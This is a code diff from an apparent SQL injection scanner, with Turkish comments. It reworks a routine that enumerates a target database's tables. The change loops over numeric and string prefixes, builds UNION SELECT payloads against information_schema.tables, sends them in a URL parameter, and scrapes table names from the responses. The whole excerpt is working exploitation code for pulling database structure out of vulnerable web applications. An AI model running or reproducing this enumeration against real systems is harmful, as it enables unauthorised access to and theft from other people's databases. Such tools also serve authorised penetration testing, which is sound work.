@@ -398,20 +398,29 @@ class SQLiScanner:
             # Veritabani adini encode et
             db_encoded = database.replace("'", "\\'")  
             
-            payload = f"1' UNION SELECT {payload_str} FROM information_schema.tables WHERE table_schema='{db_encoded}'--"
-            test_url = self._inject_payload(url, param_name, payload)
-            response = self.session.get(test_url, timeout=self.timeout)
-            
-            table_pattern = r'\b([a-zA-Z0-9_]{2,64})\b'
-            matches = re.findall(table_pattern, response.text)
-            
-            seen = set()
-            for match in matches:
-                if match not in seen and len(match) > 1:
-                    tables.append(match)
-                    seen.add(match)
-                    if len(tables) >= 20:
-                        break
+            # Hem numeric hem string dene
+            for prefix in ["55", "55'", "1'"]:
+                payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.tables WHERE table_schema='{db_encoded}'--"
+                test_url = self._inject_payload(url, param_name, payload)
+                response = self.session.get(test_url, timeout=self.timeout)
+                
+                if response.status_code != 200:
+                    continue
+                
+                table_pattern = r'\b([a-zA-Z0-9_]{2,64})\b'
+                matches = re.findall(table_pattern, response.text)
+                
+                seen = set()
+                for match in matches:
+                    if match not in seen and len(match) > 1:
+                        tables.append(match)
+                        seen.add(match)
+                        if len(tables) >= 20:
+                            break
+                
+                # Eger table bulunduysa dongu'den cik
+                if tables:
+                    break
             
             return tables
         except Exception as e:
